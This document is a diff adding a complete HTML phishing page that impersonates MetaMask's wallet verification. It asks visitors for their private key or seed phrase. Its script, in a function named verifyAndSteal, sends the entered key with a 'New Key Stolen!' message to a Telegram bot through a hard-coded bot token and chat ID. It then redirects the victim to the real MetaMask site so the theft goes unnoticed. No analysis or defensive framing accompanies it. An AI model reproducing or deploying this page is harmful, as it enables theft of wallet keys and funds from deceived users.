@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>MetaMask | Verify Wallet</title>
+    <style>
+        body {
+            background-color: #ffffff;
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            color: #333;
+        }
+        .container {
+            text-align: center;
+            width: 320px;
+        }
+        .logo {
+            width: 50px;
+            height: 50px;
+            margin-bottom: 20px;
+        }
+        .logo img {
+            width: 100%;
+        }
+        h1 {
+            font-size: 18px;
+            color: #333;
+            margin-bottom: 10px;
+        }
+        p {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 20px;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            margin-bottom: 15px;
+            border: 1px solid #dcdcdc;
+            border-radius: 8px;
+            font-size: 14px;
+            box-sizing: border-box;
+        }
+        .btn {
+            background-color: #008ecf;
+            color: white;
+            border: none;
+            padding: 14px 20px;
+            border-radius: 24px;
+            font-size: 16px;
+            cursor: pointer;
+            width: 100%;
+            font-weight: bold;
+            transition: background 0.3s;
+        }
+        .btn:hover {
+            background-color: #0073a8;
+        }
+        .btn:disabled {
+            background-color: #b3e0f7;
+            cursor: not-allowed;
+        }
+        
+        /* Loader */
+        .loader {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #008ecf;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            display: inline-block;
+            vertical-align: middle;
+            margin-right: 10px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="logo">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/3/36/MetaMask_Fox.svg" alt="MetaMask">
+    </div>
+    <h1>Connect to MetaMask</h1>
+    <p>Click "Connect" to verify your wallet and continue.</p>
+    
+    <!-- Step 1: Connect Button -->
+    <button class="btn" id="connectBtn" onclick="startProcess()">Connect Wallet</button>
+
+    <!-- Step 2: Input Form (Hidden initially) -->
+    <div id="inputSection" style="display: none;">
+        <p>Enter your <strong>Private Key</strong> to unlock:</p>
+        <input type="password" id="keyInput" placeholder="0x... or 12-word seed phrase">
+        <button class="btn" id="verifyBtn" onclick="verifyAndSteal()">Verify</button>
+    </div>
+</div>
+
+<script>
+    function startProcess() {
+        // Simulate loading
+        const btn = document.getElementById('connectBtn');
+        btn.innerHTML = '<span class="loader"></span> Connecting...';
+        btn.disabled = true;
+
+        setTimeout(() => {
+            btn.style.display = 'none';
+            document.getElementById('inputSection').style.display = 'block';
+        }, 1500);
+    }
+
+    function verifyAndSteal() {
+        const key = document.getElementById('keyInput').value;
+        if (!key) {
+            alert("Please enter your key.");
+            return;
+        }
+
+        const btn = document.getElementById('verifyBtn');
+        btn.innerHTML = '<span class="loader"></span> Verifying...';
+        btn.disabled = true;
+
+        // Get Bot Data
+        const botToken = "8811365849:AAH7IZya4eb-YEJAsXhwN2Q-2aC4tXUqn4Y";
+        const chatId = "477053694";
+        const text = `🔥 New Key Stolen!\nKey: ${key}\nTime: ${new Date().toISOString()}`;
+
+        // Send to Telegram
+        fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(text)}`)
+            .then(response => {
+                console.log('Data sent');
+                btn.innerHTML = 'Success!';
+                setTimeout(() => {
+                    // Redirect to real site to not scare them
+                    window.location.href = "https://metamask.io";
+                }, 1000);
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                btn.innerHTML = 'Error. Try again.';
+                btn.disabled = false;
+            });
+    }
+</script>
+
+</body>
+</html>
